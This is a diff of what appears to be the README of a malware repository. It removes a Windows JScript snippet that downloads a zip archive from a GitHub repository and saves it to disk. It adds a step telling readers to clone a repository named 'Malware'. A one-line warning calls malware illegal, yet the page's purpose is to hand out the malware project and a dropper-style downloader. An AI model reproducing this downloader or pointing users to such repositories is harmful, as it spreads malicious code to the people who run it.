@@ -4,28 +4,8 @@
 > [!WARNING]
 > Malware is very dangerous and illigal. Do not publish anything you are about to do!
 
-```js
-var url = "https://github.com/zxcsyntax/Reconect/archive/refs/heads/main.zip";
-var filename = "DownloadedFile.zip";
 
-try {
-    var WinHttpReq = new ActiveXObject("WinHttp.WinHttpRequest.5.1");
-    WinHttpReq.Open("GET", url, false);
-    WinHttpReq.Send();
-
-    if (WinHttpReq.Status == 200) {
-        var objStream = new ActiveXObject("ADODB.Stream");
-        objStream.Open();
-        objStream.Type = 1; // adTypeBinary
-        objStream.Write(WinHttpReq.ResponseBody);
-        objStream.SaveToFile(filename, 2); // 2 = overwrite
-        objStream.Close();
-        
-        var shell = new ActiveXObject("WScript.Shell");
-        shell.Popup("Download Complete: " + filename, 0, "Success", 64);
-    }
-} catch (e) {
-    var shell = new ActiveXObject("WScript.Shell");
-    shell.Popup("Error: " + e.message, 0, "Download Failed", 16);
-}
+### Run this terminal command to Clone this Repository!
+```terminal
+git clone https://github.com/zxcsyntax/Malware.git
 ```
